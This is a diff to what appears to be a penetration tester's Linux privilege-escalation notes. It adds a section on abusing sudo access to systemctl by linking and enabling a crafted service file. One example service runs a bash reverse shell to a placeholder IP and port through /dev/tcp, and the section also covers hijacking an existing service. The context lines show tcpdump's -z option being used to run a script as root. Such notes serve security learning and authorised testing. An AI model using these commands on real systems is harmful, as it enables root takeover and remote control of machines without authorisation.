@@ -15,6 +15,30 @@ It is worth checking if the allowed app (tcpdump in above example) is one of the
 sudo /usr/sbin/tcpdump -ln -i ens192 -w /dev/null -W 1 -G 1 -z /tmp/.test -Z root
 ```
 
+Another example would be systemctl, if we are able to point the service to whjatever service file:
+```
+[Service]
+Type=oneshot
+ExecStart=/path/to/command
+[Install]
+WantedBy=multi-user.target
+#Echo the above to a .service file
+systemctl link /path/to/temp-file.service
+systemctl enable --now /path/to/temp-file.service
+###Example Service File (Gives a revshell)
+[Service]
+Type=oneshot
+ExecStart=/bin/bash -c '/bin/bash -i >& /dev/tcp/<ip>/<port> 0>&1'
+[Install]
+WantedBy=multi-user.target
+```
+If we are only able to edit an existing service, modify service type and ExecStart then we are good to go, remember we need:
+```
+systemctl daemon-reload
+systemctl restart <service_name>
+```
+
+```
 We can also abuse sudo right if it is granted in a laxed way, take a look at example below:
 ```
 csmith@NIX02:~$ sudo -l
